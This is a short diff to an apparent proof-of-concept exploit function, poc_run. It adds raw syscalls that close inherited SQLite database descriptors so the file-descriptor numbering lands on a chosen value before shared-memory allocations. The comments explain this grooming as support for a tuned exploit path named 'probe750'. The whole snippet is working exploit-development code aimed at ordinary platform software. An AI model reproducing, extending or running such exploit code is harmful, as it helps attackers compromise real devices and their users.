@@ -595,6 +595,13 @@ function poc_run() {
   const q = p749;
   if (R === 0) {
     const plan = [
+      // Force firstDup=14: close the Guide's inherited ApplicationCache.db handles
+      // (fd5/8/9 = SQLite main + -wal + -shm, validated by content) before our own
+      // opens. On a 17-state these drop the +3 to 14; on a native-14 boot they're
+      // not open (close -> EBADF no-op). Either way probe750 runs its tuned 14 path.
+      p749S(6, [5], 'closeAC0'),
+      p749S(6, [8], 'closeAC1'),
+      p749S(6, [9], 'closeAC2'),
       p749S(5, [q.gcPath, 2], 'open_gc'),
       p749S(482, [1, P749_SHMT | P749_SHMBIG, 0x180], 'shm'),
       p749S(482, [1, P749_SHMT, 0x180], 'xfer'),
